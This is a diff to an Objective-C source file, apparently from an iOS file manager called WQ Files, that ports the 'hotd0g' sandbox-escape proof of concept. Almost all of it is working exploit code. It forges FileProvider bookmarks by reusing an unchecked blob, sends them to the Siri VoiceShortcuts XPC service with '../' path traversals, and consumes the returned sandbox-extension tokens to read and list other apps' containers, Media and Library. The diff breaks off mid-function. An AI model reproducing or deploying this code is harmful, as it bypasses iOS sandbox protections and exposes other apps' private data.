@@ -5,23 +5,39 @@
 //  hotd0g by Simon Münch (lostfnm), https://github.com/lostfnm/hotd0g,
 //  GPL-3.0-or-later. See WQHotdog.h for what the bug is.
 //
-//  Ported from the public proof of concept, trimmed to the one capability WQ
-//  Files needs: turn a path into a consumed sandbox-extension handle. The
-//  diagnostics, inode sweep and provider probing of the original are left out;
-//  the bookmark surgery (the hard, byte-exact part) is kept faithfully.
+//  Ported from the public proof of concept, trimmed to the capability WQ
+//  Files needs: turn a path into a consumed sandbox-extension handle, and
+//  list a folder after granting it. The bookmark surgery (the hard,
+//  byte-exact part) is kept faithfully.
 //
-//  Not tried on a device. worse_query stays the primary route in wq_grant;
-//  this is only reached when worse_query refuses a path under a reachable root
-//  (notably on iOS 27.3, where worse_query is patched and this is not).
+//  Enhancements over the first port, adapted from iOSVNNews/M7C10
+//  (WQHotd0gBridge.m, GPL-3.0-or-later) and rooootdev/blobswap:
+//    - the PhotosFileProvider traversal also reaches /private/var/mobile and
+//      /private/var/mobile/Library, so Library paths no longer depend on the
+//      slow LocalStorage inode walk;
+//    - a failed VoiceShortcuts connection is retried and reported with the
+//      missing-entitlement hint (com.apple.developer.siri, XPC 4097);
+//    - carrier discovery accepts the Mobile Documents bookmark itself, a
+//      shared "File Provider Storage" folder, and the saved picker result;
+//    - wq_hotdog_list_dir lets the container parents be listed directly,
+//      which replaces the multi-hour inode scan on iOS 18.
+//
+//  worse_query stays the primary route where it works; hotd0g is used when
+//  worse_query is unavailable (iOS < 26, no App Group, or iOS 27.3 beta 2+),
+//  or first when the user selects Prefer hotd0g.
 //
 
 #import "WQHotdog.h"
 #import "WQAccess.h"           // wq_log
+#import <TargetConditionals.h>
 #import <dlfcn.h>
 #import <dirent.h>
+#import <errno.h>
+#import <fcntl.h>
 #import <string.h>
 #import <sys/stat.h>
 #import <libkern/OSByteOrder.h>
+#import <unistd.h>
 
 // Forward-declared only: we never build a FileProvider object, we read the
 // wrapper the daemon returns by KVC, so the framework need not be linked.
@@ -30,6 +46,7 @@
 // The daemon's reply carries three arguments. A bare (id) reply block yields a
 // misleading INTERRUPTED error, so the signature must match exactly.
 @protocol WQHDVoiceShortcuts <NSObject>
+- (void)getVoiceShortcutsWithCompletion:(void (^)(NSArray *shortcuts, NSError *error))completion;
 - (void)resolveBookmarkData:(NSData *)data
                  completion:(void (^)(FPSandboxingURLWrapper *wrapper, NSData *bookmark, NSError *error))completion;
 @end
@@ -41,25 +58,99 @@
 @protocol WQHDXPCConnection <NSObject>
 - (instancetype)initWithMachServiceName:(NSString *)name options:(NSUInteger)options;
 @property (readwrite, retain) NSXPCInterface *remoteObjectInterface;
+- (void)setInterruptionHandler:(void (^)(void))handler;
+- (void)setInvalidationHandler:(void (^)(void))handler;
 - (id)remoteObjectProxyWithErrorHandler:(void (^)(NSError *error))handler;
 - (void)resume;
+- (void)invalidate;
 @end
 
-// NSFileProviderManager, reached dynamically (FileProvider is dlopen'd, not
-// linked). getDomains and managerForDomain: are class methods, called on the
-// Class through this instance-method declaration the way the XPC trick above
-// works. Used to find a carrier when iCloud Drive is off: the "On My iPhone"
-// (LocalStorage) domain is a FileProvider too, and its root URL bookmarks to a
-// FileProvider identifier just like iCloud Drive's.
-@protocol WQHDFileProvider <NSObject>
-- (void)getDomainsWithCompletionHandler:(void (^)(NSArray *domains, NSError *error))completion;
-- (id)managerForDomain:(id)domain;
-- (void)getUserVisibleURLForItemIdentifier:(NSString *)identifier
-                         completionHandler:(void (^)(NSURL *url, NSError *error))completion;
+@protocol WQHDXPCInterface <NSObject>
++ (id)interfaceWithProtocol:(Protocol *)protocol;
+- (void)setClasses:(NSSet<Class> *)classes forSelector:(SEL)sel argumentIndex:(NSUInteger)arg ofReply:(BOOL)ofReply;
+- (NSSet<Class> *)classesForSelector:(SEL)sel argumentIndex:(NSUInteger)arg ofReply:(BOOL)ofReply;
 @end
+
+#pragma mark - state
+
+static NSRecursiveLock *wq_hd_lock(void)
+{
+    static NSRecursiveLock *lock;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{ lock = [NSRecursiveLock new]; });
+    return lock;
+}
+
+static NSString *gHDStatus = @"not probed yet";
+static CFAbsoluteTime gHDLastConnectFailure;
+static CFAbsoluteTime gHDLastCarrierAttempt;
+static BOOL gHDConnected;
+static BOOL gHDCarrierSearched;
+static NSData *gCarrierBM;
+static NSString *gCarrierBlob;
+static NSMutableDictionary<NSString *, NSNumber *> *gHDFailedPaths;
+
+// A short negative cache: a folder that just failed is retried after a few
+// seconds (a picker result, a cold daemon). It must not retry 200 containers
+// per scan while the signature or carrier is broken.
+static const NSTimeInterval kWQHDFailureRetry __attribute__((unused)) = 6.0;
+static const NSTimeInterval kWQHDConnectRetry __attribute__((unused)) = 5.0;
+
+#if TARGET_OS_IPHONE && !TARGET_OS_SIMULATOR
+static void wq_hd_set_status(NSString *status)
+{
+    NSRecursiveLock *lock = wq_hd_lock();
+    [lock lock];
+    gHDStatus = [status copy] ?: @"unknown";
+    [lock unlock];
+}
+#endif
+
+NSString *wq_hotdog_status(void)
+{
+    NSRecursiveLock *lock = wq_hd_lock();
+    [lock lock];
+    NSString *status = [gHDStatus copy] ?: @"unknown";
+    [lock unlock];
+    return status;
+}
+
+#if TARGET_OS_IPHONE && !TARGET_OS_SIMULATOR
+static BOOL wq_hd_path_recently_failed(NSString *path)
+{
+    NSRecursiveLock *lock = wq_hd_lock();
+    [lock lock];
+    NSNumber *at = gHDFailedPaths[path];
+    BOOL recent = at && CFAbsoluteTimeGetCurrent() - at.doubleValue < kWQHDFailureRetry;
+    [lock unlock];
+    return recent;
+}
+
+static void wq_hd_note_failure(NSString *path)
+{
+    NSRecursiveLock *lock = wq_hd_lock();
+    [lock lock];
+    if (!gHDFailedPaths) gHDFailedPaths = [NSMutableDictionary new];
+    if (gHDFailedPaths.count > 2048) [gHDFailedPaths removeAllObjects];
+    gHDFailedPaths[path] = @(CFAbsoluteTimeGetCurrent());
+    [lock unlock];
+}
+
+#endif
+
+static void wq_hd_clear_failures(void)
+{
+    NSRecursiveLock *lock = wq_hd_lock();
+    [lock lock];
+    [gHDFailedPaths removeAllObjects];
+    gHDLastConnectFailure = 0;
+    gHDLastCarrierAttempt = 0;
+    [lock unlock];
+}
 
 #pragma mark - sandbox extension primitives (resolved like worse_query does)
 
+#if TARGET_OS_IPHONE && !TARGET_OS_SIMULATOR
 static int64_t wq_hd_consume(const char *token)
 {
     typedef int64_t (*consume_fn)(const char *);
@@ -69,81 +160,112 @@ static int64_t wq_hd_consume(const char *token)
     return consume ? consume(token) : -1;
 }
 
-#pragma mark - connection
-
-static id gConnection;            // NSXPCConnection
-static id<WQHDVoiceShortcuts> gProxy;
-static dispatch_once_t gConnectOnce;
-static BOOL gConnectOK;
-
-static void wq_hd_load_frameworks(void)
+static void wq_hd_release(int64_t handle)
 {
-    // So the daemon's real VCVoiceShortcutManagerXPCInterface protocol is
-    // defined in this process and the wire signature can't be ours to get
-    // wrong. Failures are harmless: the local declaration above is the fallback.
-    static const char *const frameworks[] = {
-        "/System/Library/PrivateFrameworks/VoiceShortcuts.framework/VoiceShortcuts",
-        "/System/Library/PrivateFrameworks/WorkflowKit.framework/WorkflowKit",
-        "/System/Library/Frameworks/FileProvider.framework/FileProvider",
-    };
-    for (size_t i = 0; i < sizeof(frameworks) / sizeof(frameworks[0]); i++)
-        (void)dlopen(frameworks[i], RTLD_NOW | RTLD_LOCAL);
+    typedef int (*release_fn)(int64_t);
+    static release_fn release;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{ release = (release_fn)dlsym(RTLD_DEFAULT, "sandbox_extension_release"); });
+    if (release && handle >= 0) release(handle);
 }
 
-static void wq_hd_connect(void)
+static int64_t wq_hd_consume_scope(NSData *scope)
 {
-    dispatch_once(&gConnectOnce, ^{
-        wq_hd_load_frameworks();
-        Class cls = NSClassFromString(@"NSXPCConnection");
-        id<WQHDXPCConnection> conn = [(id<WQHDXPCConnection>)[cls alloc]
-            initWithMachServiceName:@"com.apple.siri.VoiceShortcuts.xpc" options:0];
-        if (!conn) {
-            wq_log(@"hotdog: could not open com.apple.siri.VoiceShortcuts.xpc");
-            return;
-        }
-        Protocol *real = NSProtocolFromString(@"VCVoiceShortcutManagerXPCInterface");
-        conn.remoteObjectInterface = real
-            ? [NSXPCInterface interfaceWithProtocol:real]
-            : [NSXPCInterface interfaceWithProtocol:@protocol(WQHDVoiceShortcuts)];
-        [conn resume];
-        gConnection = conn;
-        gProxy = (id<WQHDVoiceShortcuts>)[conn remoteObjectProxyWithErrorHandler:^(NSError *e) {
-            wq_log(@"hotdog: proxy error %@ %ld", e.domain, (long)e.code);
-        }];
-        gConnectOK = gProxy != nil;
-        wq_log(@"hotdog: connected to VoiceShortcuts (%@ protocol)", real ? @"real" : @"local");
-    });
+    if (!scope.length) return -1;
+    NSMutableData *z = [scope mutableCopy];
+    char nul = 0;
+    [z appendBytes:&nul length:1];
+    return wq_hd_consume((const char *)z.bytes);
 }
 
-// One synchronous resolveBookmarkData: round trip. Returns the scope token
-// (the sandbox extension) and the path the daemon resolved to, or nil.
-static NSData *wq_hd_resolve_bookmark(NSData *bookmark, NSString **outPath)
+#endif
+
+#if TARGET_OS_IPHONE && !TARGET_OS_SIMULATOR
+// A path is usable after a token when it can be opened or listed. The daemon
+// may answer with a parent (a "../" traversal), so compare by trying the
+// request, not by trusting the reply's URL spelling.
+static BOOL wq_hd_openable(NSString *path)
 {
-    if (outPath) *outPath = nil;
-    if (!gProxy) return nil;
-    __block NSData *scope = nil;
-    __block NSString *path = nil;
-    dispatch_semaphore_t sem = dispatch_semaphore_create(0);
-    [gProxy resolveBookmarkData:bookmark completion:^(FPSandboxingURLWrapper *wrapper, NSData *bm, NSError *error) {
-        (void)bm;
-        id w = (id)wrapper;
-        if (w) {
-            @try {
-                scope = [w valueForKey:@"scope"];
-                path = [[w valueForKey:@"url"] path];
-            } @catch (NSException *ex) {
-                wq_log(@"hotdog: wrapper KVC failed: %@", ex.reason);
-            }
-        }
-        if (error && !scope) wq_log(@"hotdog: resolve error %@ %ld", error.domain, (long)error.code);
-        dispatch_semaphore_signal(sem);
-    }];
-    if (dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, 8 * NSEC_PER_SEC)) != 0) {
-        wq_log(@"hotdog: resolveBookmarkData got no reply within 8s");
-        return nil;
+    const char *p = path.fileSystemRepresentation;
+    if (!p) return NO;
+    DIR *d = opendir(p);
+    if (d) { closedir(d); return YES; }
+    int fd = open(p, O_RDONLY | O_CLOEXEC | O_NONBLOCK);
+    if (fd >= 0) { close(fd); return YES; }
+    return NO;
+}
+#endif
+
+#pragma mark - routes
+
+static NSString *const kContainersRoot = @"/private/var/mobile/Containers";
+static NSString *const kMediaRoot = @"/private/var/mobile/Media";
+static NSString *const kLibraryRoot = @"/private/var/mobile/Library";
+static NSString *const kMobileRoot = @"/private/var/mobile";
+static NSString *const kPhotosProvider = @"com.apple.mobileslideshow.PhotosFileProvider";
+static NSString *const kLocalStorageProvider = @"com.apple.FileProvider.LocalStorage";
+
+static NSString *wq_hd_norm(NSString *path)
+{
+    // Standardize first, then add /private. On some releases
+    // -stringByStandardizingPath returns the /var/... spelling; prefixing first
+    // would then leave "/private/var/..." as "/var/..." (or vice versa), and
+    // every supported-path test would fail silently. WQAccess's wq_norm uses
+    // the same order for the same reason.
+    NSString *p = (path ?: @"").stringByStandardizingPath;
+    if ([p hasPrefix:@"/var/"]) p = [@"/private" stringByAppendingString:p];
+    return p;
+}
+
+static BOOL wq_hd_under(NSString *path, NSString *root)
+{
+    return [path isEqualToString:root] || [path hasPrefix:[root stringByAppendingString:@"/"]];
+}
+
+BOOL wq_hotdog_supports(NSString *path)
+{
+    NSString *canonical = wq_hd_norm(path);
+    BOOL supported = [canonical isEqualToString:kMobileRoot] ||
+                     wq_hd_under(canonical, kContainersRoot) ||
+                     wq_hd_under(canonical, kMediaRoot) ||
+                     wq_hd_under(canonical, kLibraryRoot);
+    // A path under mobile that normalization turned into an unsupported
+    // spelling is exactly the bug that made hotd0g skip silently on iOS 18.
+    if (!supported && ([canonical hasPrefix:@"/private/var/mobile"] || [canonical hasPrefix:@"/var/mobile"]))
+        wq_log(@"hotdog: %@ (canonical %@) is outside the reachable roots", path, canonical);
+    return supported;
+}
+
+// PhotosFileProvider's own tree sits four levels under Containers. Climbing
+// out with "../" reaches Containers (4), the mobile home (5), Media (5, then
+// into Media) and Library (5, then into Library).
+static __attribute__((unused)) NSString *wq_hd_photos_item(NSString *canonical)
+{
+    if ([canonical isEqualToString:kMobileRoot]) return @"../../../../..";
+    if ([canonical isEqualToString:kMediaRoot]) return @"../../../../../Media";
+    if ([canonical hasPrefix:[kMediaRoot stringByAppendingString:@"/"]])
+        return [@"../../../../../Media" stringByAppendingString:[canonical substringFromIndex:kMediaRoot.length]];
+    if ([canonical isEqualToString:kLibraryRoot]) return @"../../../../../Library";
+    if ([canonical hasPrefix:[kLibraryRoot stringByAppendingString:@"/"]])
+        return [@"../../../../../Library" stringByAppendingString:[canonical substringFromIndex:kLibraryRoot.length]];
+    if ([canonical isEqualToString:kContainersRoot]) return @"../../../..";
+    if ([canonical hasPrefix:[kContainersRoot stringByAppendingString:@"/"]])
+        return [@"../../../../" stringByAppendingString:[canonical substringFromIndex:kContainersRoot.length + 1]];
+    return nil;
+}
+
+// Directory children as full paths. Kept separate so the host fixtures can
+// check that a listing is never returned as bare names (the bug that made
+// every app-container grant fail with "no token" on iOS 18.5).
+static __attribute__((unused)) NSArray<NSString *> *wq_hd_child_paths(NSString *dir, NSArray<NSString *> *names)
+{
+    NSMutableArray<NSString *> *children = [NSMutableArray arrayWithCapacity:names.count];
+    for (NSString *name in names) {
+        if (!name.length) continue;
+        [children addObject:[dir stringByAppendingPathComponent:name]];
     }
-    if (scope.length && outPath) *outPath = path;
-    return scope.length ? scope : nil;
+    [children sortUsingSelector:@selector(compare:)];
+    return children;
 }
 
 #pragma mark - bookmark blob surgery
@@ -252,7 +374,7 @@ static NSData *wq_bm_record(NSData *bm, uint32_t key)
 }
 
 // Full rebuild replacing ONE TOC key's record wholesale (new bytes and type).
-static NSData *wq_bm_rebuild(NSData *src, uint32_t key, NSData *newRec, uint32_t newType)
+static __attribute__((unused)) NSData *wq_bm_rebuild(NSData *src, uint32_t key, NSData *newRec, uint32_t newType)
 {
     BOOL ok = YES;
     uint32_t hdr = wq_bm_read32(src, 12, &ok);
@@ -332,33 +454,79 @@ static NSData *wq_bm_rebuild(NSData *src, uint32_t key, NSData *newRec, uint32_t
 
 #pragma mark - the carrier bookmark
 
-// A real bookmark we can make (iCloud Drive's local root), plus the HMAC blob
-// from its FileProvider identifier. The daemon never rechecks the blob, so we
-// keep it verbatim and swap only the provider, domain and item around it.
-// Bookmark a URL and, if the bookmark carries a FileProvider identifier
-// (key 0x2070), lift the blob from it. `label` names it in the Log.
+// A real FileProvider bookmark supplies the opaque prefix the daemon expects.
+// The vulnerable resolve path does not recheck it against the replacement
+// provider/domain/item, so a bookmark from LocalStorage ("On My iPhone") is
+// just as usable as one from CloudDocs.
+static NSString *const kWQHotdogCarrierPref = @"WQHotdogCarrierBookmark.v1";
+
+// The blob is base64 and may itself contain "/", so split at the provider
+// ("/com.") instead of taking the second "/"-separated component.
+static BOOL wq_hd_parse_fp_blob(NSString *fpid, NSString **outBlob)
+{
+    if (![fpid isKindOfClass:NSString.class] || ![fpid hasPrefix:@"fp:/"]) return NO;
+    NSRange provider = [fpid rangeOfString:@"/com." options:0 range:NSMakeRange(4, fpid.length - 4)];
+    if (provider.location != NSNotFound && provider.location > 4) {
+        NSString *blob = [fpid substringWithRange:NSMakeRange(4, provider.location - 4)];
+        if (blob.length) { if (outBlob) *outBlob = blob; return YES; }
+    }
+    NSArray<NSString *> *parts = [fpid componentsSeparatedByString:@"/"];
+    if (parts.count >= 4 && [parts[1] length]) {
+        if (outBlob) *outBlob = parts[1];
+        return YES;
+    }
+    return NO;
+}
+
+// Validate and split a bookmark's FileProvider identifier (key 0x2070).
+static BOOL wq_hd_carrier_from_bookmark(NSData *b, NSData **outBM, NSString **outBlob)
+{
+    if (!b.length) return NO;
+    NSData *rec = wq_bm_record(b, 0x2070);
+    NSString *fpid = rec ? [[NSString alloc] initWithData:rec encoding:NSUTF8StringEncoding] : nil;
+    NSString *blob = nil;
+    if (!wq_hd_parse_fp_blob(fpid, &blob)) return NO;
+    if (outBM) *outBM = b;
+    if (outBlob) *outBlob = blob;
+    return YES;
+}
+
+static BOOL wq_hd_bookmark_for(NSString *path, NSData **outBM, NSError **outError)
+{
+    NSError *e = nil;
+    NSData *bm = [[NSURL fileURLWithPath:path] bookmarkDataWithOptions:0
+                                        includingResourceValuesForKeys:nil
+                                                         relativeToURL:nil
+                                                                 error:&e];
+    if (outBM) *outBM = bm;
+    if (outError) *outError = e;
+    return bm.length > 0;
+}
+
+// Bookmark a URL and lift the opaque blob from its FileProvider identifier.
+// `label` names the source in the Log without exposing the blob itself.
 static BOOL wq_hd_carrier_from_url(NSURL *url, NSString *label, NSData **outBM, NSString **outBlob)
 {
     BOOL scoped = [url startAccessingSecurityScopedResource];
+    NSData *b = nil;
     NSError *e = nil;
-    NSData *b = [url bookmarkDataWithOptions:0 includingResourceValuesForKeys:nil relativeToURL:nil error:&e];
+    BOOL made = wq_hd_bookmark_for(url.path, &b, &e);
     if (scoped) [url stopAccessingSecurityScopedResource];
-    if (!b.length) {
+    if (!made) {
         wq_log(@"hotdog: carrier %@: bookmark failed (%@ %ld)", label, e.domain, (long)e.code);
         return NO;
     }
-    NSData *rec = wq_bm_record(b, 0x2070);
-    NSString *fpid = rec ? [[NSString alloc] initWithData:rec encoding:NSUTF8StringEncoding] : nil;
-    NSArray *parts = [fpid componentsSeparatedByString:@"/"];   // fp: / blob / provider / domain / item
-    if (parts.count < 4) {
+    if (!wq_hd_carrier_from_bookmark(b, outBM, outBlob)) {
         wq_log(@"hotdog: carrier %@: bookmark has no FileProvider identifier", label);
         return NO;
     }
-    *outBM = b;
-    *outBlob = parts[1];
-    wq_log(@"hotdog: carrier from %@ (provider %@)", label, parts[2]);
+    wq_log(@"hotdog: carrier from %@", label);
     return YES;
 }
+
+#if TARGET_OS_IPHONE && !TARGET_OS_SIMULATOR
+static BOOL wq_hd_resolve_bookmark(NSData *bm, NSString **outURL, NSData **outScope,
+                                   NSTimeInterval timeout, NSString **outError);
 
 // Try one candidate path as a carrier.
 static BOOL wq_hd_carrier_from(NSString *path, NSData **outBM, NSString **outBlob)
@@ -371,84 +539,491 @@ static BOOL wq_hd_carrier_from(NSString *path, NSData **outBM, NSString **outBlo
     return wq_hd_carrier_from_url([NSURL fileURLWithPath:path], path.lastPathComponent, outBM, outBlob);
 }
 
-// One synchronous call that returns via a completion block, with a timeout.
-static id wq_hd_await(NSTimeInterval timeout, void (^start)(void (^done)(id value)))
+// Scan a folder for any real FileProvider bookmark (the folder itself or one
+// of up to 16 children, depth-first). Used for "Mobile Documents" providers
+// and for a shared "File Provider Storage" folder.
+static BOOL wq_hd_scan_carrier_dir(NSString *dir, NSUInteger depth, NSData **outBM, NSString **outBlob)
 {
-    __block id result = nil;
-    dispatch_semaphore_t sem = dispatch_semaphore_create(0);
-    start(^(id value) { result = value; dispatch_semaphore_signal(sem); });
-    if (dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, (int64_t)(timeout * NSEC_PER_SEC))) != 0)
-        return nil;
-    return result;
-}
-
-// No iCloud Drive: look for any registered FileProvider domain ("On My iPhone"
-// / LocalStorage is one even with iCloud off) and bookmark its root. Every step
-// is logged so one device run shows what is available.
-static BOOL wq_hd_carrier_from_fileprovider(NSData **outBM, NSString **outBlob)
-{
-    Class cls = NSClassFromString(@"NSFileProviderManager");
-    if (!cls) { wq_log(@"hotdog: NSFileProviderManager unavailable"); return NO; }
-    NSArray *domains = wq_hd_await(5, ^(void (^done)(id)) {
-        [(id<WQHDFileProvider>)cls getDomainsWithCompletionHandler:^(NSArray *d, NSError *e) {
-            if (e) wq_log(@"hotdog: getDomains error %@ %ld", e.domain, (long)e.code);
-            done(d);
-        }];
-    });
-    wq_log(@"hotdog: %lu FileProvider domain(s)", (unsigned long)domains.count);
-    for (id domain in domains) {
-        NSString *ident = [domain valueForKey:@"identifier"];
-        NSString *name = [domain valueForKey:@"displayName"];
-        wq_log(@"hotdog:   domain %@ (%@)", ident, name);
-        id mgr = [(id<WQHDFileProvider>)cls managerForDomain:domain];
-        if (!mgr) continue;
-        NSURL *root = wq_hd_await(5, ^(void (^done)(id)) {
-            [(id<WQHDFileProvider>)mgr getUserVisibleURLForItemIdentifier:@"NSFileProviderRootContainerItemIdentifier"
-                                                       completionHandler:^(NSURL *u, NSError *e) {
-                if (e) wq_log(@"hotdog:   %@: no root URL (%@ %ld)", ident, e.domain, (long)e.code);
-                done(u);
-            }];
-        });
-        if (root && wq_hd_carrier_from_url(root, name ?: ident, outBM, outBlob)) return YES;
+    NSData *b = nil;
+    if (wq_hd_bookmark_for(dir, &b, NULL) && wq_hd_carrier_from_bookmark(b, outBM, outBlob)) return YES;
+    if (depth == 0) return NO;
+    NSArray<NSString *> *entries = [NSFileManager.defaultManager contentsOfDirectoryAtPath:dir error:NULL];
+    if (!entries) return NO;
+    NSUInteger checked = 0;
+    for (NSString *entry in [entries sortedArrayUsingSelector:@selector(compare:)]) {
+        if ([entry hasPrefix:@"."]) continue;
+        NSString *child = [dir stringByAppendingPathComponent:entry];
+        if (wq_hd_bookmark_for(child, &b, NULL) && wq_hd_carrier_from_bookmark(b, outBM, outBlob)) return YES;
+        if (depth > 1 && wq_hd_scan_carrier_dir(child, depth - 1, outBM, outBlob)) return YES;
+        if (++checked >= 16) break;
     }
     return NO;
 }
 
-// A real bookmark we can make that is backed by a FileProvider, plus the HMAC
-// blob from its identifier. The daemon never rechecks the blob, so we keep it
-// verbatim and swap only the provider, domain and item around it. iCloud
-// Drive's local root is the usual source; if it is off, any other provider
-// folder under Mobile Documents will do just as well.
+static NSArray<NSString *> *wq_hd_mobile_document_candidates(void)
+{
+    NSMutableArray *out = [NSMutableArray array];
+    NSString *docs = [kLibraryRoot stringByAppendingPathComponent:@"Mobile Documents"];
+    [out addObject:docs];
+    [out addObject:[docs stringByAppendingPathComponent:@"com~apple~CloudDocs"]];
+    NSArray *children = [NSFileManager.defaultManager contentsOfDirectoryAtPath:docs error:NULL];
+    for (NSString *child in [children sortedArrayUsingSelector:@selector(compare:)]) {
+        if ([child hasPrefix:@"."] || [child isEqualToString:@"com~apple~CloudDocs"]) continue;
+        [out addObject:[docs stringByAppendingPathComponent:child]];
+    }
+    return out;
+}
+
+// A shared "File Provider Storage" folder is the on-disk half of an "On My
+// iPhone" provider. The AppGroup parent is normally denied; when a grant from
+// worse_query is around (iOS 26/27), this can still find a carrier without the
+// picker. It is only a convenience: the picker below is the reliable route.
+static BOOL wq_hd_file_provider_storage_carrier(NSData **outBM, NSString **outBlob)
+{
+    NSString *root = @"/private/var/mobile/Containers/Shared/AppGroup";
+    NSArray<NSString *> *children = [NSFileManager.defaultManager contentsOfDirectoryAtPath:root error:NULL];
+    for (NSString *child in children) {
+        NSString *storage = [[root stringByAppendingPathComponent:child]
+                             stringByAppendingPathComponent:@"File Provider Storage"];
+        struct stat st;
+        if (lstat(storage.fileSystemRepresentation, &st) != 0 || !S_ISDIR(st.st_mode)) continue;
+        if (wq_hd_scan_carrier_dir(storage, 2, outBM, outBlob)) {
+            wq_log(@"hotdog: carrier from File Provider Storage (%@)", child);
+            return YES;
+        }
+    }
+    return NO;
+}
+
+// The first automatic lookup. With iCloud Drive on, its Mobile Documents
+// bookmark is itself a FileProvider bookmark; otherwise resolving it gives
+// temporary access so CloudDocs and the other provider folders can be
+// bookmarked. Every step is logged, so one device run shows what exists.
+static BOOL wq_hd_find_automatic_carrier(NSData **outBM, NSString **outBlob)
+{
+    NSString *docs = [kLibraryRoot stringByAppendingPathComponent:@"Mobile Documents"];
+    NSData *docsBM = nil;
+    NSError *docsError = nil;
+    if (wq_hd_bookmark_for(docs, &docsBM, &docsError) && docsBM.length) {
+        if (wq_hd_carrier_from_bookmark(docsBM, outBM, outBlob)) {
+            wq_log(@"hotdog: carrier is the Mobile Documents bookmark");
+            return YES;
+        }
+        // Access to the folder first, or a denied parent looks like a missing
+        // CloudDocs directory when its bookmark is made below.
+        NSData *scope = nil;
+        NSString *error = nil;
+        if (wq_hd_resolve_bookmark(docsBM, NULL, &scope, 4.0, &error) && scope.length) {
+            (void)wq_hd_consume_scope(scope);
+            wq_log(@"hotdog: Mobile Documents bootstrap granted");
+        } else {
+            wq_log(@"hotdog: Mobile Documents bootstrap failed (%@)", error ?: @"no token");
+        }
+    } else {
+        wq_log(@"hotdog: Mobile Documents bookmark failed (%@ %ld)", docsError.domain, (long)docsError.code);
+    }
+
+    for (NSString *candidate in wq_hd_mobile_document_candidates()) {
+        if (wq_hd_carrier_from(candidate, outBM, outBlob)) return YES;
+    }
+    if (wq_hd_scan_carrier_dir(docs, 2, outBM, outBlob)) {
+        wq_log(@"hotdog: carrier from a Mobile Documents child");
+        return YES;
+    }
+    if (wq_hd_file_provider_storage_carrier(outBM, outBlob)) return YES;
+    return NO;
+}
+
+#endif
+
+static void wq_hd_install_carrier(NSData *bm, NSString *blob)
+{
+    NSRecursiveLock *lock = wq_hd_lock();
+    [lock lock];
+    gCarrierBM = bm;
+    gCarrierBlob = blob;
+    gHDCarrierSearched = YES;
+    [NSUserDefaults.standardUserDefaults setObject:bm forKey:kWQHotdogCarrierPref];
+    [lock unlock];
+    wq_hd_clear_failures();
+}
+
+// Prefer the explicitly chosen/persisted carrier. Only when none exists, try
+// the automatic sources above. Unlike dispatch_once, this cache can be
+// replaced after a successful picker result even when the first lookup failed.
+#if TARGET_OS_IPHONE && !TARGET_OS_SIMULATOR
 static BOOL wq_hd_carrier(NSData **outBM, NSString **outBlob)
 {
-    static NSData *bm;
-    static NSString *blob;
-    static dispatch_once_t once;
-    dispatch_once(&once, ^{
-        NSString *docs = @"/private/var/mobile/Library/Mobile Documents";
-        NSData *b = nil;
-        NSString *bl = nil;
-        if (wq_hd_carrier_from([docs stringByAppendingPathComponent:@"com~apple~CloudDocs"], &b, &bl)) {
-            bm = b; blob = bl; return;
+    NSRecursiveLock *lock = wq_hd_lock();
+    [lock lock];
+    if (gCarrierBM.length && gCarrierBlob.length) {
+        if (outBM) *outBM = gCarrierBM;
+        if (outBlob) *outBlob = gCarrierBlob;
+        [lock unlock];
+        return YES;
+    }
+    CFAbsoluteTime now = CFAbsoluteTimeGetCurrent();
+    if (gHDCarrierSearched && now - gHDLastCarrierAttempt < kWQHDFailureRetry) {
+        [lock unlock];
+        return NO;
+    }
+    gHDCarrierSearched = YES;
+    gHDLastCarrierAttempt = now;
+    [lock unlock];
+
+    NSData *bm = nil;
+    NSString *blob = nil;
+    NSData *saved = [NSUserDefaults.standardUserDefaults dataForKey:kWQHotdogCarrierPref];
+    if (wq_hd_carrier_from_bookmark(saved, &bm, &blob)) {
+        wq_hd_install_carrier(bm, blob);
+        wq_log(@"hotdog: using saved FileProvider carrier");
+    } else {
+        if (saved) [NSUserDefaults.standardUserDefaults removeObjectForKey:kWQHotdogCarrierPref];
+        if (wq_hd_find_automatic_carrier(&bm, &blob)) {
+            wq_hd_install_carrier(bm, blob);
         }
-        // CloudDocs absent or empty: any other FileProvider container will do.
-        NSArray<NSString *> *children = [[NSFileManager.defaultManager contentsOfDirectoryAtPath:docs error:NULL]
-                                         sortedArrayUsingSelector:@selector(compare:)];
-        for (NSString *child in children) {
-            if ([child hasPrefix:@"."] || [child isEqualToString:@"com~apple~CloudDocs"]) continue;
-            if (wq_hd_carrier_from([docs stringByAppendingPathComponent:child], &b, &bl)) {
-                bm = b; blob = bl; return;
+    }
+    BOOL ok = bm.length && blob.length;
+    if (!ok) {
+        NSString *reason = @"no FileProvider carrier; choose a folder under On My iPhone in hotd0g Local Setup";
+        wq_log(@"hotdog: %@", reason);
+        wq_hd_set_status(reason);
+    } else if (outBM && outBlob) {
+        *outBM = bm;
+        *outBlob = blob;
+    }
+    return ok;
+}
+
+#endif
+
+BOOL wq_hotdog_set_carrier_url(NSURL *url)
+{
+    if (!url.isFileURL) return NO;
+    NSData *bm = nil;
+    NSString *blob = nil;
+    if (!wq_hd_carrier_from_url(url, url.lastPathComponent ?: @"picked item", &bm, &blob)) return NO;
+    wq_hd_install_carrier(bm, blob);
+    wq_log(@"hotdog: local carrier saved (%lu bookmark bytes)", (unsigned long)bm.length);
+    return YES;
+}
+
+BOOL wq_hotdog_has_carrier(void)
+{
+    NSRecursiveLock *lock = wq_hd_lock();
+    [lock lock];
+    BOOL ready = gCarrierBM.length && gCarrierBlob.length;
+    [lock unlock];
+    if (ready) return YES;
+    NSData *saved = [NSUserDefaults.standardUserDefaults dataForKey:kWQHotdogCarrierPref];
+    if (wq_hd_carrier_from_bookmark(saved, NULL, NULL)) return YES;
+    // A cheap look at the automatic sources: bookmark creation only, no XPC.
+    // With iCloud Drive on, the Mobile Documents bookmark itself, or the
+    // CloudDocs folder inside it, carries a FileProvider identifier even when
+    // listing the folder is denied.
+    NSString *docs = [kLibraryRoot stringByAppendingPathComponent:@"Mobile Documents"];
+    NSData *docsBM = nil;
+    if (wq_hd_bookmark_for(docs, &docsBM, NULL) && wq_hd_carrier_from_bookmark(docsBM, NULL, NULL)) return YES;
+    NSData *cloudBM = nil;
+    if (wq_hd_bookmark_for([docs stringByAppendingPathComponent:@"com~apple~CloudDocs"], &cloudBM, NULL) &&
+        wq_hd_carrier_from_bookmark(cloudBM, NULL, NULL)) return YES;
